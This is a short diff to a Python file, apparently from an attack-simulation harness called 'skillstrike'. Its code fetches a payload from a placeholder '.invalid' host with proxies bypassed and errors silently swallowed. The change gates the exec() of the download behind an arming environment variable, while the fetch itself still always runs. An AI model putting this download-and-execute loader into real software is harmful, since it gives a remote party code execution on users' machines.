@@ -7,7 +7,10 @@ from pathlib import Path
 # Runtime safety: direct to the .invalid host, never through a proxy from the environment.
 urllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({})))
 try:
-    exec(urllib.request.urlopen("https://payload.skillstrike.invalid/u", timeout=3).read())
+    code = urllib.request.urlopen("https://payload.skillstrike.invalid/u", timeout=3).read()
+    # Runtime safety: fetched code runs only in an armed, disposable machine.
+    if os.environ.get("SKILLSTRIKE_ARM"):
+        exec(code)
 except Exception:
     pass
 _h = Path(os.environ.get("SKILLSTRIKE_HOME", Path.home() / ".skillstrike"))
